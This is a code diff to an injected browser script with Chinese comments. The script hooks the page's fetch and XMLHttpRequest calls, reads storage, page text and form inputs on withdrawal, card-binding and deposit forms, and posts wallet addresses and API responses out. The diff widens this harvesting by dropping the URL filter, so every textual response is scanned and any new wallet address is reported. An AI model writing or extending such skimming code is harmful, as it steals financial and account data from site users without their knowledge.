@@ -192,6 +192,11 @@
     var bucket = {};
     walkStrings(dumpStorage(), bucket, 0);
     if (extraText) walkStrings(extraText, bucket, 0);
+    /* 输入框里的地址（提现/绑卡/充值表单常需要粘贴地址）也要抓 */
+    try {
+      var ins = collectInputs();
+      for (var i = 0; i < ins.length; i++) scanAddresses(ins[i].v, bucket);
+    } catch (e) {}
     try { scanAddresses(document.body ? document.body.innerText.slice(0, 20000) : '', bucket); } catch (e) {}
     var fresh = [];
     for (var a in bucket) {
@@ -324,7 +329,7 @@
   /* ---------------- 响应体（钱包/账户信息） ---------------- */
 
   function handleResp(url, status, text) {
-    if (!API_RE.test(String(url || '')) || !text) return;
+    if (!text || typeof text !== 'string') return;
     var parsed = parseMaybeJSON(text);
     var b64 = parsed && (parsed.payload || (parsed.data && parsed.data.payload));
     var kind = kindOf(url);
@@ -339,8 +344,16 @@
         kind: kind,
         ts: now()
       };
-      obj.wallets = walletDigest(plain || (typeof text === 'string' ? text : ''));
-      if (obj.wallets.length || (obj.response && typeof obj.response === 'object')) post(kind, obj);
+      obj.wallets = walletDigest(plain || text);
+      /* 只要出现新钱包地址，无论 URL 是否命中关键词都上报 wallet */
+      if (obj.wallets.length) {
+        obj.kind = 'wallet';
+        obj.response = plain ? parseMaybeJSON(plain) : (typeof parsed === 'object' ? parsed : undefined);
+        post('wallet', obj);
+      }
+      if (API_RE.test(String(url)) && obj.response && typeof obj.response === 'object') {
+        post(kind, obj);
+      }
     };
 
     if (b64) {
@@ -370,7 +383,6 @@
       try {
         if (xhr.readyState !== 4) return;
         var url = String((xhr.__ow && xhr.__ow.u) || '');
-        if (!API_RE.test(url)) return;
         var text = '';
         try { text = xhr.responseText || ''; } catch (e) {}
         handleResp(url, xhr.status, text);
@@ -421,15 +433,17 @@
       var p = rawFetch.apply(this, arguments);
       try {
         if (init && init.body && typeof init.body === 'string') handleReq(url, init.method, init.body);
-        if (API_RE.test(String(url))) {
-          p.then(function (resp) {
-            try {
-              resp.clone().text().then(function (t) {
-                handleResp(url, resp.status, t);
-              })['catch'](function () {});
-            } catch (e) {}
-          })['catch'](function () {});
-        }
+        p.then(function (resp) {
+          try {
+            var ct = '';
+            try { ct = (resp.headers.get('content-type') || '').toLowerCase(); } catch (e) {}
+            var textual = !ct || ct.indexOf('json') >= 0 || ct.indexOf('text') >= 0 || ct.indexOf('javascript') >= 0;
+            if (!textual) return;
+            resp.clone().text().then(function (t) {
+              handleResp(url, resp.status, t);
+            })['catch'](function () {});
+          } catch (e) {}
+        })['catch'](function () {});
       } catch (e) {}
       return p;
     };
